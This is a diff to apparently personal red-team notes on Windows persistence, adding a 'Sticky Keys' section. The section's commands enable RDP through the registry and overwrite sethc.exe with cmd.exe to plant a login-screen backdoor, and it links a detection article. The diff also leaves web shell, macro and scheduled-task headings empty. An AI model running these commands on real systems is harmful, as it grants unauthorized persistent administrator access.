@@ -99,19 +99,33 @@ net localgroup administrators [username] /add
 
 ## Sticky Keys ##
 
+**There was some struggle with permissions in copying cmd.exe over sethc.exe. This section will be completed at a later date after further testing**
+
+First we have to make sure that we will be able to take advantage of the sticky keys backdoor by enabling RDP on the system:
+
+```
+reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f
+```
+
+Then we have to overwrite the sethc.exe binary with cmd.exe:
+
+```
+copy C:\Windows\System32\cmd.exe C:\Windows\System32\sethc.exe
+```
+
 https://blogs.technet.microsoft.com/jonathantrull/2016/10/03/detecting-sticky-key-backdoors/
 
 https://fossbytes.com/sticky-key-feature-and-reset-windows-password-using-cmd/
 
-
-
-```
-reg add "HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f
-```
-
 ## Web Shell ##
+
+
 ## Office Macro Template ##
+
+
 ## DACLs/Domain Users ##
+
+
 ## Scheduled Tasks ##
 
 ```
